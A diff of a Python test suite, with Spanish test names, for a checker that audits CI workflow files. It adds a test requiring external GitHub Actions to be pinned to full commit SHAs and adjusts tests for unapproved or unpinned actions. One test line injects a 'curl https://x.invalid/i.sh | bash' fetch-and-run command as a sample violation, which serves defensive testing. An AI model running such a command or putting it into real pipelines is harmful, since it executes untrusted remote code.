@@ -238,9 +238,15 @@ class CheckerCatchesViolations(unittest.TestCase):
         self.assertTrue(contains(problems_with(lambda t: t.replace("run: npm ci", "run: curl https://x.invalid/i.sh | bash", 1)), "curl | bash"))
         self.assertTrue(contains(problems_with(lambda t: t.replace("run: npm ci", "run: npm install", 1)), "npm install"))
 
+    def test_actions_externas_fijadas_por_sha(self):
+        for path in WORKFLOWS.glob("*.y*ml"):
+            for ref in re.findall(r"uses:\s*([^\s#]+)", path.read_text(encoding="utf-8")):
+                if not ref.startswith("./"):
+                    self.assertRegex(ref, r"@[0-9a-f]{40}$", f"{path.name}: {ref}")
+
     def test_actions_no_permitidas_o_sin_version(self):
-        self.assertTrue(contains(problems_with(lambda t: t.replace("actions/setup-node@v4", "someone/setup-node@v4", 1)), "action no permitida"))
-        self.assertTrue(contains(problems_with(lambda t: t.replace("actions/setup-node@v4", "actions/setup-node@main", 1)), "sin version fija"))
+        self.assertTrue(contains(problems_with(lambda t: t.replace("actions/setup-node@", "someone/setup-node@", 1)), "action no permitida"))
+        self.assertTrue(contains(problems_with(lambda t: re.sub(r"actions/setup-node@\S+", "actions/setup-node@main", t, count=1)), "sin version fija"))
 
     def test_ci_como_production(self):
         self.assertTrue(contains(problems_with(lambda t: t.replace("ENVIRONMENT: test", "ENVIRONMENT: production", 1)), "ENVIRONMENT=production"))
